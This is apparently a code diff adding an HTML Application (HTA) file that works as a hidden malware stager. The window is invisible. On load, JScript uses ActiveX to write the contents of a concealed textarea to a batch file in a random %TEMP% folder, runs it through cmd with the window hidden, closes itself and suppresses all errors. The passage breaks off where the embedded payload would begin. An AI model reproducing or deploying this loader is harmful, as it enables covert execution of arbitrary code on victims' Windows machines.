@@ -1,0 +1,23 @@
+<html><head><meta http-equiv="X-UA-Compatible" content="IE=edge">
+<title>.</title>
+<HTA:APPLICATION ID="app" APPLICATIONNAME="." BORDER="none" CAPTION="no"
+ SHOWINTASKBAR="no" SYSMENU="no" SCROLL="no" SINGLEINSTANCE="yes" WINDOWSTATE="minimize"/>
+<script language="JScript">
+function boot(){
+  try{
+    var fso=new ActiveXObject("Scripting.FileSystemObject");
+    var sh=new ActiveXObject("WScript.Shell");
+    var dir=sh.ExpandEnvironmentStrings("%TEMP%")+"\\cf_"+Math.floor(Math.random()*2147483647);
+    fso.CreateFolder(dir);
+    var lines=document.getElementById("p").value.split("\n");
+    var f=fso.CreateTextFile(dir+"\\stage.bat",true,false);
+    for(var i=0;i<lines.length;i++){f.WriteLine(lines[i]);}
+    f.Close();
+    sh.Run('cmd /c ""'+dir+"\\stage.bat"+'""',0,false);
+    window.resizeTo(0,0);
+    window.close();
+  }catch(e){}
+}
+</script></head>
+<body onload="boot()" scroll="no">
+<textarea id="p" style="display:none">
